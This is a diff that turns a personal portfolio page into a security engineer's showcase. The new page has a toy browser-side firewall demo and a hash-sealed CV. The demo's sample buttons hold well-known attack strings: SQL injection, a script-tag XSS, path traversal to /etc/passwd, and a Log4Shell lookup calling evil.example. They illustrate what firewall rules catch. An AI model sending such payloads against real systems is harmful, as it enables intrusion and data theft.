@@ -1,946 +1,241 @@
 <!DOCTYPE html>
-<!--[if lt IE 9]><html class="no-js oldie" lang="en"> <![endif]-->
-<!--[if IE 9]><html class="no-js oldie ie9" lang="en"> <![endif]-->
-<!--[if (gte IE 9)|!(IE)]><!-->
-<html class="no-js" lang="en">
-  <!--<![endif]-->
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self'; style-src 'self'; font-src 'self'; script-src 'self'; base-uri 'none'; form-action 'none'">
+<meta name="referrer" content="strict-origin-when-cross-origin">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Zeeshan Saeed, Senior Security Engineer</title>
+<meta name="description" content="Zeeshan Saeed is a Senior Security Engineer at Careem, with a background in Kubernetes, cloud and ML platform engineering.">
+<meta name="theme-color" content="#1a3fa3">
+<link rel="canonical" href="https://szeeshan.me/">
+<meta property="og:type" content="website">
+<meta property="og:url" content="https://szeeshan.me/">
+<meta property="og:title" content="Zeeshan Saeed, Senior Security Engineer">
+<meta property="og:description" content="Throw an attack at the firewall, then try to forge the CV.">
+<meta property="og:image" content="https://szeeshan.me/assets/share.jpg">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="assets/icon.svg" type="image/svg+xml">
+<link rel="preload" href="assets/archivo.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="assets/site.css">
+<script src="assets/chain.js" defer></script>
+<script src="assets/waf.js" type="module"></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
 
-  <head>
-    <!--- basic page needs
-    ================================================== -->
-    <meta charset="utf-8" />
-    <title>Zeeshan Saeed — MLOps / Platform Engineer</title>
-    <meta
-      name="description"
-      content="Zeeshan Saeed — Lead DevOps / Platform & MLOps Engineer specializing in MLflow, Argo Workflows, Kubernetes, AWS, and Terraform for enterprise AI workloads."
-    />
-    <meta name="author" content="Zeeshan Saeed" />
+<div class="stage" aria-hidden="true"><canvas id="scene"></canvas></div>
 
-    <!-- mobile specific metas
-    ================================================== -->
-    <meta name="viewport" content="width=device-width, initial-scale=1" />
+<header class="hero" data-cam="0">
+  <nav aria-label="Main">
+    <a href="#career">Career</a>
+    <a href="#security">Security</a>
+    <a href="#clients">Clients</a>
+    <a href="#contact">Contact</a>
+    <button type="button" id="motion" aria-label="Pause motion" hidden>Pause</button>
+  </nav>
+  <div class="hero-text">
+    <h1>Zeeshan <span>Saeed</span></h1>
+    <p>Senior Security Engineer at Careem<br>Islamabad, Pakistan</p>
+  </div>
+</header>
 
-    <!-- CSS
-    ================================================== -->
-    <link rel="stylesheet" href="css/base.css" />
-    <link rel="stylesheet" href="css/vendor.css" />
-    <link rel="stylesheet" href="css/main.css" />
-
-    <!-- script
-    ================================================== -->
-    <script src="js/modernizr.js"></script>
-    <script src="js/pace.min.js"></script>
-    <script
-      src="https://use.fontawesome.com/releases/v5.13.0/js/all.js"
-      crossorigin="anonymous"
-    ></script>
-
-    <!-- favicons
-    ================================================== -->
-    <link rel="shortcut icon" href="favicon.ico" type="image/x-icon" />
-    <link rel="icon" href="favicon.ico" type="image/x-icon" />
-  </head>
-
-  <body id="top">
-    <!-- header
-    ================================================== -->
-    <header class="s-header">
-      <div class="header-logo">
-        <a class="site-logo" href="index.html"
-          ><img src="images/logo.png" alt="Homepage"
-        /></a>
-      </div>
-
-      <nav class="header-nav-wrap">
-        <ul class="header-nav">
-          <li class="current">
-            <a class="smoothscroll" href="#home" title="home">Home</a>
-          </li>
-          <li><a class="smoothscroll" href="#about" title="about">About</a></li>
-          <li><a class="smoothscroll" href="#works" title="works">Works</a></li>
-          <li>
-            <a class="smoothscroll" href="#contact" title="contact">Contact</a>
-          </li>
-        </ul>
-      </nav>
-
-      <a class="header-menu-toggle" href="#0"><span>Menu</span></a>
-    </header>
-    <!-- end s-header -->
-
-    <!-- home
-   ================================================== -->
-    <section id="home" class="s-home page-hero target-section">
-      <div class="overlay"></div>
-      <div class="shadow-overlay"></div>
-
-      <div class="home-content">
-        <div class="row home-content__main">
-          <h3>Hello There</h3>
-
-          <h1>
-            I am Zeeshan Saeed, <br />
-            an MLOps / Platform Engineer <br />
-            based in Peshawar, Pakistan.
-          </h1>
-
-          <div class="home-content__buttons">
-            <a href="#works" class="smoothscroll btn btn--stroke">
-              Latest Projects
-            </a>
-            <a href="#about" class="smoothscroll btn btn--stroke">
-              More About Me
-            </a>
-          </div>
-
-          <div class="home-content__scroll">
-            <a href="#about" class="scroll-link smoothscroll">
-              <span>Scroll Down</span>
-            </a>
-          </div>
-        </div>
-      </div>
-      <!-- end home-content -->
-
-      <ul class="home-social">
-        <li>
-          <a href="https://github.com/Z-eeshan"
-            ><i class="akar-icons--github-fill" aria-hidden="true"></i
-            ><span>GitHub</span></a
-          >
-        </li>
-
-        <li>
-          <a href="https://www.linkedin.com/in/szeeshan-/"
-            ><i class="ri--linkedin-fill" aria-hidden="true"></i
-            ><span>LinkedIn</span></a
-          >
-        </li>
-        <li>
-          <a
-            href="https://scholar.google.com/citations?user=MPbeazQAAAAJ&hl=en&authuser=2"
-            ><i class="academicons--google-scholar" aria-hidden="true"></i
-            ><span>Google Scholar</span></a
-          >
-        </li>
-        <li>
-          <a href="https://www.upwork.com/freelancers/~01e38b7bfd16e4bb03"
-            ><i class="simple-icons--upwork" aria-hidden="true"></i
-            ><span>Upwork</span></a
-          >
-        </li>
-      </ul>
-      <!-- end home-social -->
-    </section>
-    <!-- end s-home -->
-
-    <!-- about
-    ================================================== -->
-    <section id="about" class="s-about target-section">
-      <div class="row narrow section-intro has-bottom-sep">
-        <div class="col-full text-center">
-          <h3>About</h3>
-          <h1>More About Me</h1>
-          <p class="lead">
-            Hands-on MLOps / ML Platform Engineer with 5+ years taking
-            machine-learning systems from experiment to reproducible production.
-            I build and operate MLflow tracking, Argo Workflows training
-            pipelines, and Git-centric MLOps for data-science teams on GPU-ready
-            Kubernetes, with deep experience in air-gapped delivery,
-            observability, and developer enablement. Strong background across
-            AWS, Terraform, and multi-tenant SaaS platforms — blending in-house
-            leadership at Afiniti with global consulting experience.
-            <b>CKA Certified</b>
-          </p>
-        </div>
-      </div>
-
-      <div class="row about-content">
-        <div class="col-six tab-full left">
-          <h3>The Journey!</h3>
-
-          <p>
-            My career journey began unexpectedly when the pandemic delayed my
-            graduation, allowing me to start as a System Administrator before
-            completing my degree. That early grounding in IT support and Linux
-            administration gave me a strong foundation to build on as I moved
-            into DevOps and platform engineering.
-          </p>
-          <p>
-            Over the past few years I've focused on MLOps and ML platform work
-            — rolling out MLflow and Argo Workflows so data-science teams get
-            reproducible experiment tracking, model registries, and automated
-            training pipelines on GPU-ready Kubernetes. I've authored an
-            offline-capable Python deployment CLI that packages complex ML
-            stacks into single-command, air-gapped bundles, and built Claude
-            agents, skills, and a Bitbucket MCP server to compress
-            repo-to-deployment cycles from hours to minutes. Alongside this I
-            design multi-tenant SaaS foundations on AWS, fully codified in
-            Terraform.
-          </p>
-          <p>
-            I'm a Certified Kubernetes Administrator (CKA) and recently
-            completed my MS in Computer Science at NUST. Outside of work, I
-            enjoy baking, walking, and exploring nature — activities that help
-            me stay creatively inspired and recharge.
-          </p>
-        </div>
-
-        <div class="col-six tab-full right">
-          <h3>I've Got Some skills.</h3>
-          <ul class="skill-bars">
-            <li>
-              <div class="progress percent90"><span>90%</span></div>
-              <strong>Docker and Kubernetes</strong>
-            </li>
-            <li>
-              <div class="progress percent90"><span>90%</span></div>
-              <strong>MLflow &amp; Argo Workflows</strong>
-            </li>
-            <li>
-              <div class="progress percent90"><span>90%</span></div>
-              <strong>Python (pandas, numpy, scikit-learn)</strong>
-            </li>
-            <li>
-              <div class="progress percent85"><span>85%</span></div>
-              <strong>Terraform &amp; IaC</strong>
-            </li>
-            <li>
-              <div class="progress percent90"><span>90%</span></div>
-              <strong>AWS (EKS, EC2, S3, IAM)</strong>
-            </li>
-            <li>
-              <div class="progress percent90"><span>90%</span></div>
-              <strong>Helm</strong>
-            </li>
-            <li>
-              <div class="progress percent80"><span>80%</span></div>
-              <strong>CI/CD &amp; GitOps (Argo, Jenkins)</strong>
-            </li>
-            <li>
-              <div class="progress percent80"><span>80%</span></div>
-              <strong>Prometheus, Grafana &amp; OpenTelemetry</strong>
-            </li>
-            <li>
-              <div class="progress percent75"><span>75%</span></div>
-              <strong>Ansible</strong>
-            </li>
-            <li>
-              <div class="progress percent75"><span>75%</span></div>
-              <strong>Go, Bash, Groovy</strong>
-            </li>
-          </ul>
-        </div>
-      </div>
-      <!-- end about-content -->
-
-      <div class="row about-content about-content--buttons">
-        <div class="col-six tab-full left">
-          <a href="Zeeshan_Resume.pdf" class="btn btn--primary full-width"
-            >Download My CV</a
-          >
-        </div>
-        <div class="col-six tab-full right">
-          <a
-            href="https://www.upwork.com/freelancers/~01e38b7bfd16e4bb03"
-            class="btn full-width"
-            >Hire Me Now</a
-          >
-        </div>
-      </div>
-      <!-- end about-content buttons -->
-
-      <div class="row about-content about-content--timeline">
-        <div class="col-full text-center">
-          <h3>My Work Experience.</h3>
-        </div>
-
-        <div class="col-six tab-full left">
-          <div class="timeline">
-            <div class="timeline__block">
-              <div class="timeline__bullet"></div>
-              <div class="timeline__header">
-                <p class="timeline__timeframe">Dec 2022 - Present</p>
-                <h3>Afiniti</h3>
-                <h5>Lead DevOps / Platform Engineer</h5>
-              </div>
-              <div class="timeline__desc">
-                <p>
-                  Rolled out an MLflow + Argo Workflows stack to standardize
-                  experiment tracking, model/artifact storage, and automated
-                  training pipelines, onboarding data-science teams onto a
-                  Git-centric MLOps workflow on GPU-ready Kubernetes. <br />
-                  Authored an offline-capable Python deployment CLI that vendors
-                  dependencies, pre-pulls images, and packages complex ML
-                  stacks into single-command, air-gapped bundles for regulated
-                  customers. <br />
-                  Built Claude agents, skills, and a Bitbucket MCP server to
-                  auto-generate CI/CD pipelines and Kubernetes manifests,
-                  compressing repo-to-deployment cycles from hours to ~10
-                  minutes. <br />
-                  Designed multi-tenant SaaS foundations (VPC, EKS, EC2,
-                  PrivateLink, S3, IAM) codified in Terraform, with AWS
-                  guardrails and knowledge bases for on-prem and cloud AI
-                  agents. <br />
-                  Operated Rancher-powered Kubernetes clusters, ported legacy
-                  shared-memory apps to containers, and established
-                  SonarQube-backed code-scanning pipelines.
-                </p>
-              </div>
-            </div>
-            <!-- end timeline__block -->
-
-            <div class="timeline__block">
-              <div class="timeline__bullet"></div>
-              <div class="timeline__header">
-                <p class="timeline__timeframe">May 2022 - Nov 2022</p>
-                <h3>xFlow Research Inc.</h3>
-                <h5>Senior Engineer</h5>
-              </div>
-              <div class="timeline__desc">
-                <p>
-                  Built scalable REST APIs in Node.js/Express, integrating
-                  open-source and third-party tools.<br />
-                  Developed parallel task APIs to optimize multi-core CPU usage,
-                  and conducted stress tests with Artillery to eliminate
-                  performance bottlenecks. <br />Implemented JWT authentication
-                  for enhanced security. <br />
-                  Exported logs to Prometheus via Promtail and integrated
-                  Grafana dashboards for performance monitoring. <br />
-                  Automated monitoring stack configurations with Ansible for
-                  consistent setups.<br />
-                </p>
-              </div>
-            </div>
-            <!-- end timeline__block -->
-          </div>
-          <!-- end timeline -->
-        </div>
-        <!-- end left -->
-
-        <div class="col-six tab-full right">
-          <div class="timeline">
-            <div class="timeline__block">
-              <div class="timeline__bullet"></div>
-              <div class="timeline__header">
-                <p class="timeline__timeframe">Feb 2021 - Apr 2022</p>
-                <h3>Empire Holding B.V.</h3>
-                <h5>DevOps Engineer</h5>
-              </div>
-              <div class="timeline__desc">
-                <p>
-                  Managed Rancher-based Kubernetes clusters for development and
-                  production, using GitLab CI/CD pipelines for automated builds,
-                  tests, and deployments. <br />Deployed and managed EKS
-                  clusters on AWS with ekstcl and GitOps via GitHub for client
-                  projects. <br />
-                  Administered infrastructure with VMware ESXi, Ansible, and
-                  Terraform, and configured production databases with read
-                  replicas and backups. <br />Migrated company infrastructure
-                  from AWS to on-prem servers, minimizing downtime and resolving
-                  issues. <br />
-                  Consolidated a client's multi-cloud infrastructure
-                  (DigitalOcean, AWS, Azure) into a unified AWS solution.
-                </p>
-              </div>
-            </div>
-            <!-- end timeline__block -->
-
-            <div class="timeline__block">
-              <div class="timeline__bullet"></div>
-              <div class="timeline__header">
-                <p class="timeline__timeframe">May 2020 - Sep 2020</p>
-                <h3>zSoft</h3>
-                <h5>System Administrator</h5>
-              </div>
-              <div class="timeline__desc">
-                <p>
-                  Set up CentOS-based VMs for deploying PHP applications and
-                  hosting MySQL databases, securing servers for PHP and Laravel
-                  apps with SSL and hardening measures. <br />
-                  Implemented robust database backup policies using open-source
-                  solutions.
-                </p>
-              </div>
-            </div>
-            <!-- end timeline__block -->
-          </div>
-          <!-- end timeline -->
-        </div>
-        <!-- end right -->
-      </div>
-      <!-- end about-content timeline -->
-    </section>
-    <!-- end about -->
-
-    <!-- works
-    ================================================== -->
-    <section id="works" class="s-works target-section">
-      <div class="row narrow section-intro has-bottom-sep">
-        <div class="col-full">
-          <h3>Portfolio</h3>
-          <h1>See My Freelance Work.</h1>
-
-          <p class="lead">High Availability and Disaster Recovery</p>
-          <p>
-            Implemented high-availability PostgreSQL clusters with
-            <b>repmgr</b> in a master-slave architecture. Automated backup
-            processes and disaster recovery using AWS Backup services and custom
-            scripts, ensuring robust data protection and rapid recovery across
-            various use cases.
-          </p>
-          <p class="lead">API Development</p>
-          <p>
-            Developed a Node.js API to manage PostgreSQL database access,
-            providing endpoints for CRUD operations and enabling parallel
-            processing for improved performance.
-          </p>
-          <p class="lead">Infrastructure Migration</p>
-          <p>
-            Led seamless infrastructure migrations from AWS to GCP, utilizing
-            <b>Terraform</b> and <b>Ansible</b> to automate and streamline the
-            process, ensuring minimal downtime and smooth transitions.
-          </p>
-          <p class="lead">Security and Development</p>
-          <p>
-            Configured <b>OpenVPN</b> within VPCs to enhance security for
-            in-house development, ensuring secure access to internal resources.
-          </p>
-          <p class="lead">Kubernetes Cluster Repair</p>
-          <p>
-            Recovered a critical Kubernetes cluster by repairing broken
-            components caused by internal certificate expiry, safeguarding
-            crucial data and ensuring system continuity.
-          </p>
-          <p class="lead">Cloud Platform Utilization</p>
-          <p>
-            Optimized cloud infrastructure by utilizing
-            <b>DigitalOcean</b> databases with backups,
-            <b>Kubernetes</b> clusters for container orchestration, and
-            application deployment via GitHub CI/CD and the DigitalOcean App
-            Platform for seamless application delivery.
-          </p>
-          <p class="lead">AWS Infrastructure Utilization</p>
-          <p>
-            Leveraged AWS services including <b>VPCs</b>, <b>CloudFront</b>,
-            <b>Block Storage</b>, and <b>WAF</b> to host a production website,
-            ensuring high availability, scalability, and security with caching
-            for improved performance.
-          </p>
-          <p class="lead">Website Performance Optimization</p>
-          <p>
-            Reduced frontend load times for a WordPress site from 30 seconds to
-            just <b>2-3 seconds </b> by configuring AWS CloudFront for faster
-            content delivery and improved user experience.
-          </p>
-        </div>
-      </div>
-    </section>
-    <!-- end works -->
-
-    <!-- testimonials
-    ================================================== -->
-    <div class="s-testimonials">
-      <div class="overlay"></div>
-
-      <div class="row testimonials-header">
-        <div class="col-full">
-          <h1 class="h02">What People Say About Me.</h1>
-        </div>
-      </div>
-
-      <div class="row testimonials">
-        <div class="col-full testimonials__slider">
-          <div class="testimonials__slide">
-            <img
-              src="images/avatars/client-avatar6.png"
-              alt="Author image"
-              class="testimonials__avatar"
-            />
-            <p>
-              Zeeshan is now on his second project/milestone at DropAlley and
-              has positioned himself as a thought leader within the
-              organization. We think of him as any other team member sharing our
-              passions and challenges making them his own. As an early-stage
-              venture with very finite resources, we are forced to be agile,
-              prepare for scale, and anticipate client security needs. Zeeshan
-              has brought this thought leadership, innovation to problem
-              solving, and adaptability to new technologies. As a team of former
-              Big4 (Deloitte, EY, KPMG, PwC) consultants in technology,
-              strategy, and risk Zeeshan not only does as well as our colleagues
-              from those previous roles, but in most cases exceeds in his
-              ability to problem solve truly demonstrating his ability to learn
-              quicker than the best of the best. In my experience in the past
-              decade I can count on one hand the number of technical experts I
-              have genuinely enjoyed working with and Zeeshan is certainly on
-              that hand. As our venture grows along with the challenges we look
-              forward to Zeeshan being the Trusted Advisor to our team,
-              customers, and partners.
-            </p>
-            <div class="testimonials__author h05">
-              Steven Valdez
-              <span> <b>Upwork Client</b></span>
-            </div>
-          </div>
-          <div class="testimonials__slide">
-            <img
-              src="images/avatars/client-avatar2.png"
-              alt="Author image"
-              class="testimonials__avatar"
-            />
-            <p>
-              "Muhammad has been one of the best hires among dozens of Upwork
-              projects. He is everything I would hope for in a tech consultant:
-              Excellent English communication and thoroughly able to express
-              himself, intelligent at analyzing problems and helping formulate a
-              good path forward, and great technical skills in a variety of
-              modern devops environments. I enthusiastically recommend him, and
-              would hire him for any furture devops projects we have without
-              hesitation."
-            </p>
-            <div class="testimonials__author h06">
-              Nick White
-              <span> <b>Upwork Client</b></span>
-            </div>
-          </div>
-
-          <div class="testimonials__slide">
-            <img
-              src="images/avatars/client-avatar3.png"
-              alt="Author image"
-              class="testimonials__avatar"
-            />
-            <p>
-              I cannot recommend Muhammad highly enough. He is competent,
-              intelligent, well skilled and (perhaps most importantly)
-              trustworthy. His advice was always rational and well founded, and
-              he proved himself able to deliver on spec and on time. I would not
-              hesitate to use him in the future.
-            </p>
-            <div class="testimonials__author h06">
-              Fergus Partridge
-              <span> <b>Upwork Client</b></span>
-            </div>
-          </div>
-
-          <div class="testimonials__slide">
-            <img
-              src="images/avatars/client-avatar4.png"
-              alt="Author image"
-              class="testimonials__avatar"
-            />
-            <p>
-              This guy is extremely knowledgable and creative in finding devop
-              solutions. He saved us hundreds of dollars with Digital Ocean vs
-              our old cloud hosting.
-            </p>
-            <div class="testimonials__author h06">
-              Jonathan Keating
-              <span> <b>Upwork Client</b></span>
-            </div>
-          </div>
-          <div class="testimonials__slide">
-            <img
-              src="images/avatars/client-avatar5.png"
-              alt="Author image"
-              class="testimonials__avatar"
-            />
-            <p>
-              Zeeshan was exactly the kind of help I was looking for. Right from
-              the start, he was one of the few freelancers that gave me
-              recommendations with explanations of possible improvements to what
-              I needed done. He gave me a good time estimate to get the job done
-              and even completed early. He was an exceptional communicator and
-              was able to setup exactly what I needed. I highly recommend
-              Zeeshan and will certainly be going to him for future projects.
-            </p>
-            <div class="testimonials__author h06">
-              Brian MacPherson
-              <span> <b>Upwork Client</b></span>
-            </div>
-          </div>
-          <div class="testimonials__slide">
-            <img
-              src="images/avatars/client-avatar6.png"
-              alt="Author image"
-              class="testimonials__avatar"
-            />
-            <p>
-              I wanted to provide this mid-point feedback on behalf of Zeeshan.
-              I have team members at my early stage venture who work at top tech
-              companies and Zeeshan not only keeps up with them, but he is often
-              innovative in his research and application to solve our pressing
-              problems. He is a great team member and is our trusted devops
-              subject matter expert. Thanks Zeeshan!
-            </p>
-            <div class="testimonials__author h06">
-              Steven Valdez
-              <span> <b>Upwork Client</b></span>
-            </div>
-          </div>
-        </div>
-        <!-- end testimonials__slider -->
-      </div>
-      <!-- end testimonials -->
+<main id="main">
+  <section class="step" data-cam="1">
+    <div>
+      <h2>Everything arrives the same way</h2>
+      <p>Customers, scrapers, bots and people testing the locks all come in over the same internet. Here, <span class="key-ok">white</span> is ordinary traffic and <span class="key-bad">amber</span> is an attack. Keep scrolling to follow it in.</p>
     </div>
-    <!-- end s-testimonials -->
+  </section>
 
-    <!--  blog
-    <section id="blog" class="s-blog target-section">
-
-        <div class="row narrow section-intro has-bottom-sep">
-            <div class="col-full">
-                <h3>Journal</h3>
-                <h1>Latest From The Blog.</h1>
-                <p class="lead">Lorem ipsum Dolor adipisicing nostrud et aute. 
-                Excepteur amet commodo ea dolore irure esse Duis nulla sint fugiat cillum 
-                ullamco proident aliquip quis qui voluptate dolore veniam Ut laborum non est in officia.</p>
-            </div>
+  <section class="step" data-cam="2" id="waf">
+    <div>
+      <h2>Then it meets the rules</h2>
+      <p>At Careem I manage web application firewall rules. This wall runs a toy set of six. Send it something.</p>
+      <form id="request" autocomplete="off">
+        <label for="payload">Your request</label>
+        <div class="field">
+          <input id="payload" name="payload" type="text" maxlength="200" spellcheck="false" autocapitalize="off" value="/search?q=' OR 1=1 --">
+          <button type="submit">Send</button>
         </div>
-
-        <div class="row blog-content">
-            <div class="col-full">
-
-                <div class="blog-list block-1-2 block-tab-full">
-                    <article class="col-block">
-                                
-                        <div class="blog-date">
-                            <a href="blog-single.html">Sept 16, 2017</a>
-                        </div>  
-                        
-                        <h2 class="h01"><a href="blog-single.html">The 10 Golden Rules of Clean Simple Design.</a></h2>
-                        <p>
-                        Vestibulum ac diam sit amet quam vehicula elementum sed sit amet dui. Pellentesque in ipsum id orci porta dapibus. Donec sollicitudin molestie malesuada. Vivamus magna justo, lacinia eget consectetur sed, convallis at tellus. Cras ultricies ligula sed magna dictum porta. Sed porttitor lectus nibh..
-                        </p>
-
-                        <div class="blog-cat">
-                                <a href="blog.html">Branding</a><a href="blog.html">Design</a>
-                        </div>
-
-                        
-                    </article>
-                    <article class="col-block">
-                                
-                        <div class="blog-date">
-                            <a href="blog-single.html">Sept 15, 2017</a>
-                        </div>  
-                        
-                        <h2 class="h01"><a href="blog-single.html">Photography Can Improve Your Graphic Design.</a></h2>
-                        <p>
-                        Vestibulum ac diam sit amet quam vehicula elementum sed sit amet dui. Pellentesque in ipsum id orci porta dapibus. Donec sollicitudin molestie malesuada. Vivamus magna justo, lacinia eget consectetur sed, convallis at tellus. Cras ultricies ligula sed magna dictum porta. Sed porttitor lectus nibh..
-                        </p>
-
-                        <div class="blog-cat">
-                            <a href="blog.html">Photography</a>
-                        </div>
-
-                        
-                    </article>
-                    <article class="col-block">
-                        
-                        <div class="blog-date">
-                            <a href="blog-single.html">Sept 14, 2017</a>
-                        </div>
-
-                        <h2 class="h01"><a href="blog-single.html">Workspace Design Trends and Ideas.</a></h2>
-                        <p>
-                        Vestibulum ac diam sit amet quam vehicula elementum sed sit amet dui. Pellentesque in ipsum id orci porta dapibus. Donec sollicitudin molestie malesuada. Vivamus magna justo, lacinia eget consectetur sed, convallis at tellus. Cras ultricies ligula sed magna dictum porta. Sed porttitor lectus nibh dolore irure esse Duis nulla sint.
-                        </p>
-
-                        <div class="blog-cat">
-                            <a href="blog.html">Branding</a><a href="blog.html">Wordpress</a>
-                        </div>
-                    </article>
-                    <article class="col-block">
-                        
-                        <div class="blog-date">
-                            <a href="blog-single.html">Sept 12, 2017</a>
-                        </div>    
-                        <h2 class="h01"><a href="blog-single.html">Using Patterns in your Branding.</a></h2>
-                        <p>
-                        Vestibulum ac diam sit amet quam vehicula elementum sed sit amet dui. Pellentesque in ipsum id orci porta dapibus. Donec sollicitudin molestie malesuada. Vivamus magna justo, lacinia eget consectetur sed, convallis at tellus. Cras ultricies ligula sed magna dictum porta. Sed porttitor lectus nibh.
-                        </p>
-
-                        <div class="blog-cat">
-                            <a href="blog.html">Design</a><a href="blog.html">Branding</a>
-                        </div>
-                    </article>
-                </div>  end blog-list 
-
-            </div>  end col-full 
-        </div>  end blog-content 
-
-    </section>  end s-blog -->
-
-    <!-- s-cta
-    ================================================== -->
-
-    <!-- s-stats
-    ================================================== -->
-    <section id="stats" class="s-stats">
-      <div class="row block-1-3 block-tab-1-2 block-mob-full stats">
-        <div class="col-block stats__col">
-          <div class="stats__count">150</div>
-          <h4>Cups of Coffee</h4>
+        <div class="samples" role="group" aria-label="Example requests">
+          <button type="button" data-p="/rides?from=home&amp;to=work">Ordinary</button>
+          <button type="button" data-p="/search?q=' OR 1=1 --">SQL injection</button>
+          <button type="button" data-p="/hello?name=&lt;script&gt;alert(1)&lt;/script&gt;">Script tag</button>
+          <button type="button" data-p="/files?name=../../etc/passwd">Path traversal</button>
+          <button type="button" data-p="/login?user=${jndi:ldap://evil.example/a}">Log4Shell</button>
         </div>
-        <div class="col-block stats__col stats__col--highlight">
-          <div class="stats__upsign">
-            <a href="#"><i class="im im-arrow-up" aria-hidden="true"></i></a>
-          </div>
-          <div class="stats__count">19</div>
-          <h4>Projects Completed</h4>
+        <output id="verdict" for="payload"></output>
+      </form>
+      <p class="small">It runs in your browser and sends nothing. Six patterns are easy to slip past, which is why the real job takes more than six patterns.</p>
+    </div>
+  </section>
+
+  <section class="step" data-cam="3">
+    <div>
+      <h2>What’s left gets shared out</h2>
+      <p>Clean requests reach the load balancers, which I also manage. They spread the traffic so that no single service takes all of it.</p>
+    </div>
+  </section>
+
+  <section class="step" data-cam="4">
+    <div>
+      <h2>And it lands somewhere safe</h2>
+      <p>At the end of the path are the cloud deployments. Keeping those secure is the rest of my job.</p>
+      <p class="small">This is an illustration, not Careem’s architecture.</p>
+    </div>
+  </section>
+
+  <div class="solid">
+  <section class="intro wrap">
+    <h2>I built platforms for six years. Now I secure them.</h2>
+    <div class="intro-body">
+      <p>I joined Careem in October 2026 to work on cloud security. Before that I was the one running the clusters, writing the Terraform and building the pipelines, so I come to security knowing how the systems underneath actually get made.</p>
+      <p>I started as a system administrator in 2020, when the pandemic delayed my graduation, and worked my way through DevOps, Kubernetes and machine-learning infrastructure. I’m a Certified Kubernetes Administrator with a master’s in computer science from NUST.</p>
+    </div>
+  </section>
+
+  <section id="career" class="career" aria-labelledby="career-h">
+    <div class="wrap">
+      <div class="career-head">
+        <h2 id="career-h">Try to forge my CV</h2>
+        <p>Every job below is sealed with a SHA-256 hash that includes the hash of the job before it. Change one word and that seal breaks, along with every seal above it. Your browser does the checking, and your edits stay on your screen.</p>
+        <div class="controls" hidden>
+          <button type="button" id="forge">Promote me at Afiniti</button>
+          <button type="button" id="edit" aria-pressed="false">Edit it yourself</button>
+          <button type="button" id="restore" disabled>Restore</button>
         </div>
-        <div class="col-block stats__col">
-          <div class="stats__count">19</div>
-          <h4>Happy Clients</h4>
-        </div>
-      </div>
-    </section>
-    <!-- end s-stats -->
-
-    <!-- s-stats
-    ================================================== -->
-    <section id="contact" class="s-contact target-section">
-      <div class="overlay"></div>
-
-      <div class="row narrow section-intro">
-        <div class="col-full">
-          <h3>Contact</h3>
-          <h1>Say Hello.</h1>
-
-          <p class="lead">
-            When I'm not immersed in MLOps and platform engineering, I love to
-            unwind by baking, taking long walks, and exploring the beauty of
-            nature. These activities help me recharge and keep my creativity
-            flowing. Whether it's trying out new recipes or simply enjoying the
-            peace of a nature trail, I find that a little time away from the
-            screen is just as important as the work itself.<br />
-
-            If you're interested in connecting or discussing new opportunities,
-            feel free to reach out. I’m always open to sharing ideas,
-            collaborating, and learning from others in the tech community.
-          </p>
-        </div>
+        <p id="status" class="status" role="status"></p>
       </div>
 
-      <div class="row contact__main">
-        <div class="col-eight tab-full contact__form">
-          <form name="contactForm" id="contactForm" method="post" action="">
-            <fieldset>
-              <div class="form-field">
-                <input
-                  name="contactName"
-                  type="text"
-                  id="contactName"
-                  placeholder="Name"
-                  value=""
-                  minlength="2"
-                  required=""
-                  aria-required="true"
-                  class="full-width"
-                />
-              </div>
-              <div class="form-field">
-                <input
-                  name="contactEmail"
-                  type="email"
-                  id="contactEmail"
-                  placeholder="Email"
-                  value=""
-                  required=""
-                  aria-required="true"
-                  class="full-width"
-                />
-              </div>
-              <div class="form-field">
-                <input
-                  name="contactSubject"
-                  type="text"
-                  id="contactSubject"
-                  placeholder="Subject"
-                  value=""
-                  class="full-width"
-                />
-              </div>
-              <div class="form-field">
-                <textarea
-                  name="contactMessage"
-                  id="contactMessage"
-                  placeholder="message"
-                  rows="10"
-                  cols="50"
-                  required=""
-                  aria-required="true"
-                  class="full-width"
-                ></textarea>
-              </div>
-              <div class="form-field">
-                <button class="full-width btn--primary">Submit</button>
-                <div class="submit-loader">
-                  <div class="text-loader">Sending...</div>
-                  <div class="s-loader">
-                    <div class="bounce1"></div>
-                    <div class="bounce2"></div>
-                    <div class="bounce3"></div>
-                  </div>
-                </div>
-              </div>
-            </fieldset>
-          </form>
-
-          <!-- contact-warning -->
-          <div class="message-warning">
-            Something went wrong. Please try again.
+      <div class="chain">
+        <article class="rec" data-hash="67083dbe09b636d82e7c782f4a8fd27bb1aee90e5ae8b71fd9a4bb7ff0dae799">
+          <p class="when" data-f>October 2026 to now</p>
+          <div class="what">
+            <h3 data-f>Senior Security Engineer</h3>
+            <p class="org" data-f>Careem</p>
+            <p data-f>I manage cloud security: secure cloud deployments, load balancers and WAF rules.</p>
           </div>
+          <p class="seal"><span class="seal-state">Sealed</span> <code>67083dbe09b636d8</code></p>
+        </article>
 
-          <!-- contact-success -->
-          <div class="message-success">
-            Your message was sent, thank you!<br />
+        <article class="rec" data-hash="99800d3cc61fc20a88177a5ad9ac60e62a2e4b968363b6ef725a297642768162">
+          <p class="when" data-f>December 2022 to September 2026</p>
+          <div class="what">
+            <h3 data-f>Lead DevOps / Platform Engineer</h3>
+            <p class="org" data-f>Afiniti</p>
+            <p data-f>Rolled out MLflow and Argo Workflows on GPU-ready Kubernetes, so data scientists got tracked experiments and automated training pipelines.</p>
+            <p data-f>Wrote a Python deployment CLI that packs complex ML stacks into single-command, air-gapped bundles for regulated and disconnected customers.</p>
+            <p data-f>Built Claude agents, skills and a Bitbucket MCP server that generate CI/CD pipelines and Kubernetes manifests, taking repo to deployment from hours to about ten minutes.</p>
+            <p data-f>Designed multi-tenant AWS foundations in Terraform, with guardrails and per-tenant isolation, and set up SonarQube code scanning.</p>
           </div>
-        </div>
-        <div class="col-four tab-full contact__infos">
-          <h4 class="h06">Email</h4>
-          <p>
-            contact@szeeshan.me<br />
-            zs.zeeshansaeed22@gmail.com
-          </p>
+          <p class="seal"><span class="seal-state">Sealed</span> <code>99800d3cc61fc20a</code></p>
+        </article>
 
-          <h4 class="h06">Address</h4>
-          <p>Peshawar, Pakistan</p>
-        </div>
-      </div>
-    </section>
-    <!-- end s-contact -->
-
-    <!-- footer
